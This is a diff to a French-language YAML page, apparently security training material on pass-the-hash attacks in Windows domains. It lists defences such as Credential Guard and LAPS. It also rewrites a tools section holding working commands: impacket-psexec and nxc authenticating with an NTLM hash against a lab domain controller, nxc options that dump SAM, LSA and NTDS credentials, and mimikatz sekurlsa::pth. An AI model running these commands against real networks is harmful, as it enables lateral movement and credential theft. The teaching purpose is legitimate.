@@ -33,6 +33,6 @@ sections:
       - "**Parade** : Credential Guard, Restricted Admin pour RDP, comptes admin locaux uniques (LAPS), désactivation progressive de NTLM."
   - titre: Outils
     points:
-      - "`impacket-psexec -hashes :<hash> administrateur dc01.domaine.lab`"
-      - "`crackmapexec smb 10.0.0.10 -u administrateur -H <hash>`"
+      - "`impacket-psexec -hashes :<hash> domaine/administrateur@10.0.0.10` — LMHASH vide, cible dans la chaîne d'identité ; `impacket-wmiexec` et `impacket-smbexec` sur la même syntaxe."
+      - "`nxc smb 10.0.0.10 -u administrateur -H <hash>` — confirme où le hash marche (`-d domaine.lab` si besoin), puis `--sam`, `--lsa`, `--ntds` pour collecter."
       - "mimikatz `sekurlsa::pth /user:administrateur /ntlm:<hash>`"
